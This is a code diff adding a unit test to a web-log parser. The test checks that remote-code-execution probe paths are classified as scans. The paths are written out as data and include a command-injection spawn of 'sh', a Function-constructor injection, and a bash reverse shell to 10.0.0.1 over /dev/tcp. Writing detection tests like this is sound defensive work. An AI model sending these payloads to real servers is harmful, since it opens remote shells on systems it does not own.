@@ -183,6 +183,19 @@ class WebLogTests(unittest.TestCase):
         self.assertEqual(self.parse("/api/orders", 502)["event_type"], "web_error")
         self.assertEqual(self.parse("/missing", 404)["event_type"], "web_request")
 
+    def test_framework_rce_fingerprints_are_scans(self):
+        # Vite dev-server module exploit and generic command-injection payloads (Dec 2026 breach).
+        # A 200 OK on one of these would otherwise classify as an ordinary web_request.
+        for path in [
+            "/@id/__vite-browser-external",
+            "/@id/x?q=import.meta.glob('/no-such-file')",
+            "/run?cmd=require('child_process').spawn('sh')",
+            "/x?f=new%20Function('return%20process')",
+            "/x?c=bash%20-i%20>%26%20/dev/tcp/10.0.0.1/443",
+        ]:
+            with self.subTest(path=path):
+                self.assertEqual(self.parse(path, 200)["event_type"], "web_scan")
+
     def test_detect_and_reject(self):
         text = self.LINE.format(path="/.env", status=404, agent="x") + "\nnot a log line\n"
         events, rejections = parse_payload(text, "auto", "nginx", now=NOW)
